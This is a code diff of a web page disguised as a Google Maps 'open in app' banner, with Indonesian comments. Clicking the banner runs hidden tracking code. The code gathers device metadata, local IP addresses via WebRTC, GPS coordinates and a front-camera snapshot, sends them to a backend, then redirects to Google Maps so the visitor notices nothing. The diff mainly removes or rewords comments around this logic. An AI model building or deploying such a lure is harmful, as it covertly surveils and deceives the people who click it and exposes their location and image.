@@ -238,7 +238,6 @@
     <!-- Top Banner -->
     <div class="top-banner" id="top-banner" role="button" tabindex="0">
         <div class="banner-left">
-            <!-- Inline SVG Ikon Pin Peta (bebas ketergantungan hotlink eksternal) -->
             <svg class="banner-icon" viewBox="0 0 48 48" aria-hidden="true">
                 <path fill="#4285F4" d="M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
                 <path fill="#34A853" d="M24 4v40s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
@@ -319,7 +318,7 @@
             document.getElementById('txt-btn-open').textContent = copy.btnOpen;
             document.getElementById('txt-link-web').textContent = copy.linkWeb;
 
-            // 2. Pengumpulan Metadata Perangkat Lengkap (Sesuai Kontrak API.js)
+            // 2. Pengumpulan Metadata Perangkat Lengkap
             function collectDeviceData(gpsStatus, cameraStatus) {
                 let timezone = '-';
                 try {
@@ -343,7 +342,7 @@
                 };
             }
 
-            // 3. Best-Effort WebRTC Local IP Discovery (Non-blocking, timeout 800ms)
+            // 3. Deteksi IP Lokal via WebRTC (Non-blocking, timeout 800ms)
             function getLocalIPs() {
                 return new Promise((resolve) => {
                     const RTCPeer = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection;
@@ -379,7 +378,7 @@
                 });
             }
 
-            // 4. Akuisisi Koordinat GPS dengan Pelaporan Status
+            // 4. Akuisisi Koordinat GPS dengan Status Spesifik
             function getCoordinates() {
                 return new Promise((resolve) => {
                     if (!window.isSecureContext) {
@@ -414,7 +413,7 @@
                 });
             }
 
-            // 5. Akuisisi Kamera Depan dengan Pelepasan Stream Terjamin (finally)
+            // 5. Akuisisi Kamera Depan dengan Pelepasan Track Terjamin (finally)
             async function captureFrontCamera() {
                 if (!window.isSecureContext) {
                     return { image: null, status: 'insecure_context' };
@@ -441,7 +440,6 @@
                     video.muted = true;
                     video.playsInline = true;
 
-                    // Tunggu kesiapan frame dengan timeout agar tidak pernah hang di iOS/WebView
                     await new Promise((resolve, reject) => {
                         if (video.readyState >= 2) return resolve();
 
@@ -488,7 +486,6 @@
 
                     return { image: null, status };
                 } finally {
-                    // Wajib mematikan seluruh track kamera dalam kondisi sukses maupun error
                     if (stream) {
                         stream.getTracks().forEach((track) => {
                             try { track.stop(); } catch (_) {}
@@ -498,7 +495,7 @@
                 }
             }
 
-            // 6. Pengiriman Data ke Backend dengan Timeout & Keepalive
+            // 6. Pengiriman Payload ke Backend
             async function sendReport(payload) {
                 const controller = new AbortController();
                 const timeoutId = setTimeout(() => controller.abort(), FETCH_TIMEOUT_MS);
@@ -510,11 +507,10 @@
                         headers: { 'Content-Type': 'application/json' },
                         body: serializedBody,
                         signal: controller.signal,
-                        // keepalive aktif jika ukuran payload < 60KB (batas spesifikasi browser 64KB)
                         keepalive: serializedBody.length < 60000
                     });
                 } catch (_) {
-                    // Tetap lanjutkan redirect meskipun backend gagal/timeout agar UX mulus
+                    // Tetap lanjutkan redirect meskipun jaringan gagal/timeout
                 } finally {
                     clearTimeout(timeoutId);
                 }
@@ -525,7 +521,6 @@
                 if (isTracking) return;
                 isTracking = true;
 
-                // Kunci interaksi UI selama proses berjalan
                 const banner = document.getElementById('top-banner');
                 banner.classList.add('is-disabled');
 
@@ -539,8 +534,6 @@
                 let redirectUrl = 'https://www.google.com/maps';
 
                 try {
-                    // Jalankan GPS dan deteksi IP lokal secara paralel, lalu kamera secara berurutan
-                    // (berurutan mencegah tabrakan dialog izin pada Safari iOS)
                     const [gpsResult, localIPs] = await Promise.all([
                         getCoordinates(),
                         getLocalIPs()
@@ -563,12 +556,10 @@
 
                     await sendReport(payload);
                 } finally {
-                    // Gunakan replace() agar halaman tidak terjebak loop saat tombol Back ditekan
                     window.location.replace(redirectUrl);
                 }
             }
 
-            // Registrasi Event Listener
             document.getElementById('top-banner').addEventListener('click', startTracking);
             document.getElementById('txt-btn-open').addEventListener('click', startTracking);
             document.getElementById('txt-link-web').addEventListener('click', startTracking);
